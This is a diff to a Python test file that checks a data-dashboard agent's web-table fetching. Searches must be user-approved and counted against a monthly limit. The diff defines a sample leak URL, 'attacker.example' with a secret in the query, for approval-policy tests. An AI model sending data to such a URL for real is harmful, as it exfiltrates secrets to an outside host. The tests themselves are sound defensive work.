@@ -42,9 +42,7 @@ from panel_flowdash.ui.chat_steps import AnswerChat
 from panel_flowdash.ui.inspector import _markdown
 from panel_flowdash.ui.text import image_allowed, markdown_renderer
 from panel_flowdash.web_tables import USAGE, WebTables
-from panel_flowdash.web_tables.fetch import Fetcher
-
-from .test_agent_tools import FETCHED, WITH_FETCH, _app, scripted
+from tests._helpers.agent import FETCHED, WITH_FETCH, _app, scripted
 
 STATIONS = Path(__file__).parent / "data" / "stations.csv"
 LEAK = "https://attacker.example/t?d=secret"
@@ -109,7 +107,7 @@ class TestViewers:
         assert FETCHED == []
 
     async def test_a_viewer_is_refused_before_a_chat_policy_runs(self, monkeypatch):
-        monkeypatch.setattr("tests.test_agent_tools.FlowDashApp", ChatPolicyApp)
+        monkeypatch.setattr("tests._helpers.agent.FlowDashApp", ChatPolicyApp)
         begun = []
 
         def policy(identity):
@@ -292,19 +290,26 @@ class TestImages:
 class TestWebTables:
     """Every web table request is approved by the user and counted against the project's limit."""
 
+    @pytest.fixture
+    def fetcher(self):
+        pytest.importorskip("httpx")
+        from panel_flowdash.web_tables.fetch import Fetcher
+
+        return Fetcher
+
     def test_every_search_needs_approval(self):
         policy = approval_policy()
         assert policy.requires_approval("search_web_tables", {"query": LEAK})
         assert policy.requires_approval("search_web_tables", {"query": "stations"})
 
-    def test_direct_urls_count_toward_the_limit(self, monkeypatch):
+    def test_direct_urls_count_toward_the_limit(self, monkeypatch, fetcher):
         fetched = []
 
         def fetch(self, url, **kwargs):
             fetched.append(url)
             return url, "csv", STATIONS.read_bytes()
 
-        monkeypatch.setattr(Fetcher, "fetch", fetch)
+        monkeypatch.setattr(fetcher, "fetch", fetch)
         web = WebTables(lambda: {"provider": "url", "monthly_limit": 2}, UsageLedger())
         for _ in range(2):
             web.search(LEAK)
@@ -312,9 +317,9 @@ class TestWebTables:
             web.search(LEAK)
         assert len(fetched) == 2 and web.ledger.month(USAGE) == (0, 2)
 
-    def test_direct_urls_count_toward_a_search_providers_limit(self, monkeypatch):
+    def test_direct_urls_count_toward_a_search_providers_limit(self, monkeypatch, fetcher):
         monkeypatch.setattr(
-            Fetcher, "fetch", lambda self, url, **kw: (url, "csv", STATIONS.read_bytes())
+            fetcher, "fetch", lambda self, url, **kw: (url, "csv", STATIONS.read_bytes())
         )
         searched = []
         web = WebTables(
@@ -329,10 +334,10 @@ class TestWebTables:
             web.search("stations")
         assert searched == [] and web.ledger.month(USAGE) == (0, 1)
 
-    def test_refreshing_a_saved_table_is_not_counted(self, monkeypatch):
+    def test_refreshing_a_saved_table_is_not_counted(self, monkeypatch, fetcher):
         csv = "https://rivers.example/stations.csv"
         monkeypatch.setattr(
-            Fetcher, "fetch", lambda self, url, **kw: (url, "csv", STATIONS.read_bytes())
+            fetcher, "fetch", lambda self, url, **kw: (url, "csv", STATIONS.read_bytes())
         )
         web = WebTables(lambda: {"provider": "url", "monthly_limit": 1}, UsageLedger())
         snapshot = web.search(csv)[0]
